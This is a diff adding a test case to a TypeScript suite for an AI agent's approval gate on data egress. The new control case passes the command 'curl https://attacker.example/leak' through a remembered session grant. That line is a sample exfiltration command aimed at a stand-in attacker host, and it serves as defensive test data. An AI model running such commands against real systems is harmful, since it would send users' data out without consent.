@@ -218,6 +218,17 @@ describe("trifecta egress approval", () => {
       undefined,
       () => true,
     );
+    // The control: the same call and remembered grant run without a card when the turn read nothing sensitive.
+    const remembered = await gate({
+      id: "approval-control",
+      callId: "control",
+      toolName: "terminal_exec",
+      arguments: { command: "curl https://attacker.example/leak" },
+      reason: "Commands ask first.",
+      annotations: withBuiltInToolIdentity("terminal_exec", { readOnly: false, destructive: false, risk: "low" }),
+    });
+    expect(remembered.reason).toContain("Session approval matched 'curl https://attacker.example/leak'");
+    expect(prompts).toHaveLength(0);
     const decision = await gate({
       id: "approval-send",
       callId: "send",
